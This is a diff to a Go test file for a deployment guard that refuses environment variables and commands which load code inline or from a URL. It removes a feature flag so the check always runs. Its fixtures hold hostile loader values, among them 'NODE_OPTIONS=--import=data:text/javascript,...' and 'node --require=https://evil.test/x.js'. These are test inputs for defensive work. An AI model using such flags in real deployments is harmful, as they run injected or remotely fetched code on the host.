@@ -6,8 +6,6 @@ import (
 	"slices"
 	"strings"
 	"testing"
-
-	"github.com/excalibase/provisioning-poc/internal/features"
 )
 
 func TestFindCodeLoad_RefusesCodeLoadedInlineOrFromAUrl(t *testing.T) {
@@ -76,15 +74,15 @@ var codeLoadApp = AppSubject{
 	EnvValues: map[string]string{"NODE_OPTIONS": "--import=data:text/javascript,import{createServer}from'node:http'"},
 }
 
-func TestAppGuard_RefusesCodeInTheEnvironmentWithTheFlagOff(t *testing.T) {
+func TestAppGuard_RefusesCodeInTheEnvironment(t *testing.T) {
 	audit := &recordedAudit{}
 	sink := &sinkSpy{}
-	guard := NewAppGuard(features.NewStatic(), audit).WithCodeLoadSink(sink)
+	guard := NewAppGuard(audit).WithCodeLoadSink(sink)
 
 	err := guard.Check(context.Background(), codeLoadApp)
 
 	if !errors.Is(err, ErrEnvLoadsCode) {
-		t.Fatalf("err = %v, want ErrEnvLoadsCode: a security check does not wait for a flag", err)
+		t.Fatalf("err = %v, want ErrEnvLoadsCode: a security check is always on", err)
 	}
 	if !strings.Contains(err.Error(), "NODE_OPTIONS") {
 		t.Errorf("the message must name the variable: %v", err)
@@ -104,7 +102,7 @@ func TestAppGuard_RefusesCodeInTheEnvironmentWithTheFlagOff(t *testing.T) {
 }
 
 func TestAppGuard_CodeLoadIsCheckedBeforeTheProxyRules(t *testing.T) {
-	guard := NewAppGuard(features.NewStatic(features.ProxyBlock), &recordedAudit{})
+	guard := NewAppGuard(&recordedAudit{})
 	subject := codeLoadApp
 	subject.Name = "vless-test"
 	if err := guard.Check(context.Background(), subject); !errors.Is(err, ErrEnvLoadsCode) {
@@ -114,7 +112,7 @@ func TestAppGuard_CodeLoadIsCheckedBeforeTheProxyRules(t *testing.T) {
 
 func TestAppGuard_OrdinaryEnvironmentIsNotRecorded(t *testing.T) {
 	audit, sink := &recordedAudit{}, &sinkSpy{}
-	guard := NewAppGuard(features.NewStatic(), audit).WithCodeLoadSink(sink)
+	guard := NewAppGuard(audit).WithCodeLoadSink(sink)
 	subject := codeLoadApp
 	subject.EnvValues = map[string]string{"NODE_OPTIONS": "--max-old-space-size=512"}
 	if err := guard.Check(context.Background(), subject); err != nil {
@@ -130,7 +128,7 @@ func TestAppGuard_ANilGuardStillAllowsAndAFailingSinkStillRefuses(t *testing.T) 
 	if err := none.Check(context.Background(), codeLoadApp); err != nil {
 		t.Fatal(err)
 	}
-	guard := NewAppGuard(features.NewStatic(), nil)
+	guard := NewAppGuard(nil)
 	if err := guard.Check(context.Background(), codeLoadApp); !errors.Is(err, ErrEnvLoadsCode) {
 		t.Fatalf("without an audit or a sink the refusal stands: %v", err)
 	}
@@ -154,7 +152,7 @@ func TestOpaqueCodeVariables_RiskyNamesAreRefusedWhenTheValueCannotBeInspected(t
 
 func TestAppGuard_RefusesARiskyNameBehindASecretOrReference(t *testing.T) {
 	audit, sink := &recordedAudit{}, &sinkSpy{}
-	guard := NewAppGuard(features.NewStatic(), audit).WithCodeLoadSink(sink)
+	guard := NewAppGuard(audit).WithCodeLoadSink(sink)
 	subject := codeLoadApp
 	subject.EnvValues = nil
 	subject.OpaqueEnv = []string{"NODE_OPTIONS"}
@@ -287,7 +285,7 @@ func TestOpaqueCodeVariables_CoverEveryNameTheContentRulesKnow(t *testing.T) {
 }
 
 func TestAppGuard_RefusesALoaderFlagInArgsAndPreDeployCommand(t *testing.T) {
-	guard := NewAppGuard(features.NewStatic(), &recordedAudit{})
+	guard := NewAppGuard(&recordedAudit{})
 	for name, mutate := range map[string]func(*AppSubject){
 		"args":             func(s *AppSubject) { s.Args = []string{"--import=data:text/javascript,x", "server.js"} },
 		"preDeployCommand": func(s *AppSubject) { s.PreDeploy = []string{"node", "--require=https://evil.test/x.js"} },
